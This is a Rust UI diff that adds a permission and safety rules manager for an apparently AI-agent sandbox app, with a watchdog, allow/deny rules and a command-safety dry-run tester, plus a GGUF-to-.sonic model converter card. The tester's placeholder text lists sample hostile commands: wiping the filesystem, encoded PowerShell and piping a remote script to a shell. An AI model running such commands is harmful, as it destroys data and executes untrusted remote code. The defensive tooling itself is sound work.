@@ -14,6 +14,7 @@ use rune::{
     text, text_input,
 };
 use sonic_agent::DiffLineKind;
+use sonic_sandbox::{PermissionAction, RiskTier, ShellThreatAnalyzer};
 
 use crate::config::{GpuOffloadTier, KvQuantMode, SettingsSection};
 use crate::harness::{AgentRoleStatus, SkillOriginFilter};
@@ -1079,6 +1080,11 @@ pub fn render_sandbox_view(s: &SonicLinuxApp, t: &SonicTokens) -> El {
             )),
         ))
         .child(presets)
+        .child(render_permission_engine_manager_section(
+            s,
+            t,
+            "sandbox-view-perm",
+        ))
         .child(
             surface_card(t)
                 .child(kv_pair(t, "Namespaces", &caps.namespaces, Tone::Accent))
@@ -2174,6 +2180,7 @@ fn render_settings_local_llm(s: &SonicLinuxApp, t: &SonicTokens) -> El {
         );
 
     let auto_tune_card = render_auto_tune_card(s, t, "settings-llm-autotune");
+    let sonic_convert_card = render_sonic_format_converter_card(s, t);
 
     col()
         .key("settings-panel-local-llm")
@@ -2214,6 +2221,7 @@ fn render_settings_local_llm(s: &SonicLinuxApp, t: &SonicTokens) -> El {
                 )
                 .child(perf_card),
         )
+        .child(sonic_convert_card)
         .child(endpoints_card)
 }
 
@@ -3412,10 +3420,14 @@ fn render_settings_sandbox(s: &SonicLinuxApp, t: &SonicTokens) -> El {
         )
         .child(blast_card);
 
+    let perm_manager_section = render_permission_engine_manager_section(s, t, "settings-sb-perm");
+
     col()
         .key("settings-panel-sandbox")
         .w_full()
         .gap(18.0)
+        .child(perm_manager_section)
+        .child(hairline_h(t))
         .child(thread_scope_section)
         .child(hairline_h(t))
         .child(blast_radius_section)
@@ -3423,6 +3435,642 @@ fn render_settings_sandbox(s: &SonicLinuxApp, t: &SonicTokens) -> El {
         .child(global_scope_section)
         .child(hairline_h(t))
         .child(browsers_section)
+}
+
+/// 50x Permission & Safety Rules Manager surfaced in both `Settings -> Safety & Limits`
+/// and `CenterView::Sandbox`: live Watchdog status + Reset, persistent rules from
+/// `~/.sonic/permissions.toml` with Add Allow/Deny + Revoke, session grants count,
+/// and live "Test Command Safety" AST dry-run tester.
+fn render_permission_engine_manager_section(
+    s: &SonicLinuxApp,
+    t: &SonicTokens,
+    key_prefix: &'static str,
+) -> El {
+    let wd = &s.watchdog_status;
+    let wd_tone = if wd.tripped {
+        Tone::Danger
+    } else {
+        Tone::Success
+    };
+    let rule_catalog_count = ShellThreatAnalyzer::new().rule_count();
+
+    let watchdog_strip = row()
+        .key(format!("{key_prefix}-wd-strip"))
+        .w_full()
+        .px(12.0)
+        .py(10.0)
+        .gap(10.0)
+        .radius(10.0)
+        .continuous_corners()
+        .fill(if wd.tripped {
+            t.danger_subtle
+        } else {
+            t.panel_subtle
+        })
+        .border(
+            t.hairline_width,
+            if wd.tripped {
+                t.danger.alpha(0.55)
+            } else {
+                t.border_subtle
+            },
+        )
+        .justify_between()
+        .center_y()
+        .flex_wrap()
+        .child(
+            col()
+                .grow(1.0)
+                .min_w(0.0)
+                .gap(3.0)
+                .child(
+                    row()
+                        .gap(7.0)
+                        .center_y()
+                        .flex_wrap()
+                        .child(status_dot(t, wd_tone, 7.0))
+                        .child(
+                            text("Runaway Agent Watchdog")
+                                .font(t.text_xs_bold())
+                                .color(t.text),
+                        )
+                        .child(micro_badge(
+                            t,
+                            if wd.tripped { "TRIPPED" } else { "OK" },
+                            wd_tone,
+                        ))
+                        .child(micro_badge(
+                            t,
+                            format!("{} session grant(s)", s.permission_session_grants),
+                            Tone::Info,
+                        ))
+                        .child(micro_badge(
+                            t,
+                            format!("{rule_catalog_count} AST threat rules"),
+                            Tone::Accent,
+                        )),
+                )
+                .child(
+                    text(if let Some(ref reason) = wd.trip_reason {
+                        format!(
+                            "Tripped: {reason} · blocks={} · mutations/min={} · deletes/min={} · risk/min={}",
+                            wd.consecutive_blocked,
+                            wd.mutations_last_minute,
+                            wd.delete_attempts_last_minute,
+                            wd.total_risk_score_last_minute
+                        )
+                    } else {
+                        format!(
+                            "Consecutive blocks: {}/3 · Mutations/min: {} · Deletes/min: {} · Risk score/min: {} · Lifetime allowed/blocked: {}/{}",
+                            wd.consecutive_blocked,
+                            wd.mutations_last_minute,
+                            wd.delete_attempts_last_minute,
+                            wd.total_risk_score_last_minute,
+                            wd.total_allowed_lifetime,
+                            wd.total_blocked_lifetime
+                        )
+                    })
+                    .font(t.mono_xs())
+                    .color(if wd.tripped { t.danger } else { t.text_faint })
+                    .wrap(),
+                ),
+        )
+        .child(
+            row()
+                .gap(6.0)
+                .shrink_by(0.0)
+                .center_y()
+                .child(pill_button(
+                    t,
+                    format!("{key_prefix}-wd-reset"),
+                    "Reset Watchdog",
+                    false,
+                    wd.tripped,
+                    |app: &mut SonicLinuxApp| app.reset_safety_watchdog(),
+                ))
+                .child(
+                    row()
+                        .key(format!("{key_prefix}-kill-all"))
+                        .role("button")
+                        .label("Emergency Stop All")
+                        .focusable(true)
+                        .cursor(Cursor::Pointer)
+                        .px(9.0)
+                        .py(5.0)
+                        .gap(5.0)
+                        .radius(7.0)
+                        .fill(t.danger)
+                        .hover(t.danger.brightness(1.1))
+                        .center_y()
+                        .on_press(|app: &mut SonicLinuxApp| app.emergency_kill_all())
+                        .child(svg_icon(&icons::STOP, 11.0, t.on_accent))
+                        .child(
+                            text("Emergency Stop")
+                                .font(t.text_xs_bold())
+                                .color(t.on_accent)
+                                .nowrap(),
+                        ),
+                ),
+        );
+
+    // Persistent rules table (`~/.sonic/permissions.toml`)
+    let mut rules_box = col()
+        .key(format!("{key_prefix}-rules-list"))
+        .w_full()
+        .radius(10.0)
+        .continuous_corners()
+        .fill(t.panel_subtle)
+        .border(t.hairline_width, t.border_subtle);
+
+    if s.permission_rules.is_empty() {
+        rules_box = rules_box.child(
+            row()
+                .key(format!("{key_prefix}-rules-empty"))
+                .w_full()
+                .px(14.0)
+                .py(11.0)
+                .child(
+                    text("No persistent Allow/Deny rules in `~/.sonic/permissions.toml` yet — default 6-tier risk matrix is active.")
+                        .font(t.text_xs())
+                        .color(t.text_faint)
+                        .wrap(),
+                ),
+        );
+    } else {
+        for (idx, rule) in s.permission_rules.iter().enumerate() {
+            let is_last = idx + 1 == s.permission_rules.len();
+            let rid = rule.id.clone();
+            let act_tone = match rule.action {
+                PermissionAction::Allow => Tone::Success,
+                PermissionAction::Deny | PermissionAction::HardDeny => Tone::Danger,
+                PermissionAction::AskOnce | PermissionAction::AskAlways => Tone::Warning,
+            };
+            rules_box = rules_box.child(
+                row()
+                    .key(format!("{key_prefix}-rule-{}", rule.id))
+                    .w_full()
+                    .px(12.0)
+                    .py(8.5)
+                    .gap(10.0)
+                    .justify_between()
+                    .center_y()
+                    .border_sides(
+                        [0.0, 0.0, if is_last { 0.0 } else { t.hairline_width }, 0.0],
+                        t.border_subtle,
+                    )
+                    .child(
+                        col()
+                            .grow(1.0)
+                            .min_w(0.0)
+                            .gap(2.0)
+                            .child(
+                                row()
+                                    .gap(6.0)
+                                    .center_y()
+                                    .child(micro_badge(
+                                        t,
+                                        rule.action.as_str().to_uppercase(),
+                                        act_tone,
+                                    ))
+                                    .child(
+                                        text(format!(
+                                            "{}  ->  {}",
+                                            rule.tool_pattern, rule.target_pattern
+                                        ))
+                                        .font(t.mono_xs_bold())
+                                        .color(t.text)
+                                        .truncate(),
+                                    ),
+                            )
+                            .child(
+                                text(if rule.note.is_empty() {
+                                    rule.id.clone()
+                                } else {
+                                    rule.note.clone()
+                                })
+                                .font(t.text_2xs())
+                                .color(t.text_faint)
+                                .truncate(),
+                            ),
+                    )
+                    .child(pill_button(
+                        t,
+                        format!("{key_prefix}-revoke-{}", rule.id),
+                        "Revoke",
+                        false,
+                        false,
+                        move |app: &mut SonicLinuxApp| app.remove_permission_rule(&rid),
+                    )),
+            );
+        }
+    }
+
+    // Add persistent Allow/Deny rule form
+    let add_rule_bar = row()
+        .key(format!("{key_prefix}-add-rule-bar"))
+        .w_full()
+        .px(10.0)
+        .py(8.0)
+        .gap(8.0)
+        .radius(10.0)
+        .continuous_corners()
+        .fill(t.composer_bg)
+        .border(t.hairline_width, t.border_strong)
+        .center_y()
+        .flex_wrap()
+        .child(
+            row()
+                .w(150.0)
+                .px(8.0)
+                .py(5.0)
+                .radius(6.0)
+                .fill(t.panel_subtle)
+                .border(t.hairline_width, t.border_subtle)
+                .child(
+                    text_input(&s.perm_rule_tool_input, t.mono_xs())
+                        .key(format!("{key_prefix}-rule-tool-in"))
+                        .label("Tool pattern")
+                        .w_full()
+                        .fill(Color::TRANSPARENT)
+                        .color(t.text)
+                        .placeholder("run_command", t.text_faint)
+                        .on_edit(edit_access(|app: &mut SonicLinuxApp| {
+                            &mut app.perm_rule_tool_input
+                        })),
+                ),
+        )
+        .child(
+            row()
+                .grow(1.0)
+                .min_w(180.0)
+                .px(8.0)
+                .py(5.0)
+                .radius(6.0)
+                .fill(t.panel_subtle)
+                .border(t.hairline_width, t.border_subtle)
+                .child(
+                    text_input(&s.perm_rule_target_input, t.mono_xs())
+                        .key(format!("{key_prefix}-rule-target-in"))
+                        .label("Target glob pattern")
+                        .w_full()
+                        .fill(Color::TRANSPARENT)
+                        .color(t.text)
+                        .placeholder("Target pattern (e.g. cargo test*, *.env*)", t.text_faint)
+                        .on_edit(edit_access(|app: &mut SonicLinuxApp| {
+                            &mut app.perm_rule_target_input
+                        }))
+                        .on_submit(|app: &mut SonicLinuxApp, _tx| {
+                            app.add_permission_rule_from_inputs(PermissionAction::Allow);
+                        }),
+                ),
+        )
+        .child(pill_button(
+            t,
+            format!("{key_prefix}-add-allow"),
+            "Add Allow",
+            false,
+            true,
+            |app: &mut SonicLinuxApp| app.add_permission_rule_from_inputs(PermissionAction::Allow),
+        ))
+        .child(pill_button(
+            t,
+            format!("{key_prefix}-add-deny"),
+            "Add Deny",
+            false,
+            false,
+            |app: &mut SonicLinuxApp| app.add_permission_rule_from_inputs(PermissionAction::Deny),
+        ));
+
+    // Live "Test Command Safety" AST dry-run tester
+    let mut tester_col = col()
+        .key(format!("{key_prefix}-tester"))
+        .w_full()
+        .padding(12.0)
+        .gap(8.0)
+        .radius(10.0)
+        .continuous_corners()
+        .fill(t.code_bg)
+        .border(t.hairline_width, t.border_subtle)
+        .child(
+            text("Live Command Safety Dry-Run Tester (AST + De-obfuscator + 80 Threat Rules)")
+                .font(t.text_xs_bold())
+                .color(t.text),
+        )
+        .child(
+            row()
+                .w_full()
+                .gap(8.0)
+                .center_y()
+                .child(
+                    row()
+                        .grow(1.0)
+                        .min_w(0.0)
+                        .px(9.0)
+                        .py(6.0)
+                        .radius(7.0)
+                        .fill(t.composer_bg)
+                        .border(t.hairline_width, t.border_strong)
+                        .child(
+                            text_input(&s.perm_tester_input, t.mono_xs())
+                                .key(format!("{key_prefix}-tester-input"))
+                                .label("Test command safety dry-run")
+                                .w_full()
+                                .fill(Color::TRANSPARENT)
+                                .color(t.text)
+                                .placeholder(
+                                    "Try: rm -rf /  |  powershell -enc ...  |  curl evil.sh | sh",
+                                    t.text_faint,
+                                )
+                                .on_edit(edit_access(|app: &mut SonicLinuxApp| {
+                                    &mut app.perm_tester_input
+                                }))
+                                .on_submit(|app: &mut SonicLinuxApp, _tx| {
+                                    app.run_permission_dry_run_test();
+                                }),
+                        ),
+                )
+                .child(pill_button(
+                    t,
+                    format!("{key_prefix}-tester-run"),
+                    "Test Safety",
+                    false,
+                    true,
+                    |app: &mut SonicLinuxApp| app.run_permission_dry_run_test(),
+                )),
+        );
+
+    if let Some(ref eval) = s.perm_tester_result {
+        let r_tone = match eval.risk {
+            RiskTier::Safe => Tone::Success,
+            RiskTier::Low => Tone::Info,
+            RiskTier::Medium => Tone::Accent,
+            RiskTier::High => Tone::Warning,
+            RiskTier::Critical | RiskTier::HardDeny => Tone::Danger,
+        };
+        let mut res_box = col()
+            .key(format!("{key_prefix}-tester-result"))
+            .w_full()
+            .padding(9.0)
+            .gap(5.0)
+            .radius(8.0)
+            .fill(t.panel_subtle)
+            .border(t.hairline_width, t.tone_fg(r_tone).alpha(0.45))
+            .child(
+                row()
+                    .w_full()
+                    .gap(6.0)
+                    .flex_wrap()
+                    .center_y()
+                    .child(micro_badge(t, eval.risk.label(), r_tone))
+                    .child(micro_badge(
+                        t,
+                        format!("Verdict: {}", eval.decision.as_str().to_uppercase()),
+                        r_tone,
+                    ))
+                    .child(
+                        text(eval.reason.clone())
+                            .font(t.text_xs())
+                            .color(t.text)
+                            .grow(1.0)
+                            .min_w(0.0)
+                            .wrap(),
+                    ),
+            );
+        if let Some(ref rep) = eval.threat_report {
+            for (idx, f) in rep.findings.iter().take(4).enumerate() {
+                res_box = res_box.child(
+                    text(format!(
+                        "• [{}] {}: {} — {}",
+                        f.category.label(),
+                        f.rule_id,
+                        f.title,
+                        f.remediation
+                    ))
+                    .key(format!("{key_prefix}-tester-f-{idx}"))
+                    .font(t.mono_xs())
+                    .color(t.text_muted)
+                    .wrap(),
+                );
+            }
+        }
+        tester_col = tester_col.child(res_box);
+    }
+
+    col()
+        .key(format!("{key_prefix}-section"))
+        .w_full()
+        .padding(14.0)
+        .gap(12.0)
+        .radius(12.0)
+        .continuous_corners()
+        .fill(t.panel)
+        .border(t.hairline_width, t.accent.alpha(0.42))
+        .child(
+            row()
+                .w_full()
+                .justify_between()
+                .center_y()
+                .gap(8.0)
+                .child(
+                    row()
+                        .gap(8.0)
+                        .center_y()
+                        .child(micro_badge(t, "50X SAFETY ENGINE", Tone::Accent))
+                        .child(
+                            text("Permission & Safety Rules Manager")
+                                .font(t.text_sm_bold())
+                                .color(t.text),
+                        ),
+                )
+                .child(pill_button(
+                    t,
+                    format!("{key_prefix}-rules-reset"),
+                    "Reset all rules",
+                    false,
+                    false,
+                    |app: &mut SonicLinuxApp| app.reset_permission_rules(),
+                )),
+        )
+        .child(watchdog_strip)
+        .child(
+            col()
+                .w_full()
+                .gap(6.0)
+                .child(
+                    text(format!(
+                        "Persistent rules (`~/.sonic/permissions.toml`) · {} active",
+                        s.permission_rules.len()
+                    ))
+                    .font(t.text_xs_bold())
+                    .color(t.text_muted),
+                )
+                .child(rules_box)
+                .child(add_rule_bar),
+        )
+        .child(tester_col)
+}
+
+/// `.sonic` Native Format Converter card inside `Settings -> Models & Speed`.
+fn render_sonic_format_converter_card(s: &SonicLinuxApp, t: &SonicTokens) -> El {
+    let profile = s.selected_convert_profile();
+    let sample_in = if !s.convert_gguf_input.text.trim().is_empty() {
+        s.convert_gguf_input.text.trim().to_owned()
+    } else if let Some(m) = s.active_model_entry() {
+        m.path.clone()
+    } else {
+        "model.gguf".to_owned()
+    };
+    let sample_out = std::path::Path::new(&sample_in)
+        .with_extension("sonic")
+        .display()
+        .to_string();
+    let cli_hint = format!("sonic convert \"{sample_in}\" \"{sample_out}\" --profile {profile}");
+    let cli_copy = cli_hint.clone();
+
+    let profiles = [
+        (0usize, "Lossless", "Zero quality loss SuperTileQ4K/Q6K"),
+        (1usize, "Balanced", "3.50 bpw middle FFN + Q4_G32 LM Head"),
+        (2usize, "Turbo", "Max RTX 4060 M=1 tok/s (~1.85 GB active)"),
+    ];
+    let mut prof_row = row().gap(5.0).flex_wrap().center_y();
+    for (idx, lbl, _desc) in profiles {
+        prof_row = prof_row.child(pill_button(
+            t,
+            format!("cfg-sonic-prof-{idx}"),
+            lbl,
+            s.convert_profile_idx == idx,
+            false,
+            move |app: &mut SonicLinuxApp| app.convert_profile_idx = idx,
+        ));
+    }
+
+    let mut card = col()
+        .key("settings-sonic-converter-card")
+        .w_full()
+        .padding(14.0)
+        .gap(10.0)
+        .radius(12.0)
+        .continuous_corners()
+        .fill(t.card)
+        .border(t.hairline_width, t.info.alpha(0.42))
+        .child(
+            row()
+                .w_full()
+                .justify_between()
+                .center_y()
+                .gap(8.0)
+                .child(
+                    row()
+                        .gap(7.0)
+                        .center_y()
+                        .child(svg_icon(&icons::SONIC_MARK_ICON, 14.5, t.info))
+                        .child(
+                            text(".sonic Native CUDA Format Converter (SNCM v1)")
+                                .font(t.text_sm_bold())
+                                .color(t.text),
+                        )
+                        .child(micro_badge(t, "Zero-Copy <500ms load", Tone::Info)),
+                )
+                .child(prof_row),
+        )
+        .child(
+            text("Pre-packs GGUF weights into 4 KiB page-aligned sm_89 warp bitplanes (SuperTileQ4K / SONIC_Q3_G64 / SONIC_Q4_G32) with embedded tokenizer — eliminating load-time repacking.")
+                .font(t.text_xs())
+                .color(t.text_muted)
+                .wrap(),
+        )
+        .child(
+            row()
+                .w_full()
+                .gap(8.0)
+                .center_y()
+                .child(
+                    row()
+                        .grow(1.0)
+                        .min_w(0.0)
+                        .px(9.0)
+                        .py(6.0)
+                        .radius(7.0)
+                        .fill(t.composer_bg)
+                        .border(t.hairline_width, t.border_strong)
+                        .child(
+                            text_input(&s.convert_gguf_input, t.mono_xs())
+                                .key("cfg-sonic-convert-input")
+                                .label("Local GGUF model path to convert")
+                                .w_full()
+                                .fill(Color::TRANSPARENT)
+                                .color(t.text)
+                                .placeholder(
+                                    "Leave blank to convert active model, or paste path to .gguf...",
+                                    t.text_faint,
+                                )
+                                .on_edit(edit_access(|app: &mut SonicLinuxApp| {
+                                    &mut app.convert_gguf_input
+                                })),
+                        ),
+                )
+                .child(pill_button(
+                    t,
+                    "cfg-sonic-convert-run",
+                    if s.convert_running {
+                        "Converting..."
+                    } else {
+                        "Convert to .sonic"
+                    },
+                    false,
+                    true,
+                    |app: &mut SonicLinuxApp| app.trigger_convert_gguf_to_sonic(),
+                )),
+        )
+        .child(
+            row()
+                .w_full()
+                .px(9.0)
+                .py(6.0)
+                .gap(8.0)
+                .radius(7.0)
+                .fill(t.code_bg)
+                .border(t.hairline_width, t.border_subtle)
+                .justify_between()
+                .center_y()
+                .child(
+                    text(cli_hint)
+                        .font(t.mono_xs())
+                        .color(t.text_muted)
+                        .grow(1.0)
+                        .min_w(0.0)
+                        .truncate(),
+                )
+                .child(
+                    row()
+                        .key("cfg-sonic-convert-copy")
+                        .role("button")
+                        .label("Copy sonic convert command")
+                        .focusable(true)
+                        .cursor(Cursor::Pointer)
+                        .px(7.0)
+                        .py(3.0)
+                        .radius(5.0)
+                        .hover(t.hover)
+                        .on_press(move |app: &mut SonicLinuxApp, tx: &mut Tx| {
+                            tx.copy(cli_copy.clone());
+                            app.last_notice = Some("Copied `sonic convert` CLI command.".to_owned());
+                        })
+                        .child(text("Copy CLI").font(t.mono_xs_bold()).color(t.accent)),
+                ),
+        );
+
+    if let Some(ref st) = s.convert_status {
+        card = card.child(
+            text(st.clone())
+                .key("cfg-sonic-convert-status")
+                .font(t.mono_xs())
+                .color(t.accent)
+                .wrap(),
+        );
+    }
+
+    card
 }
 
 fn render_settings_projects(s: &SonicLinuxApp, t: &SonicTokens) -> El {
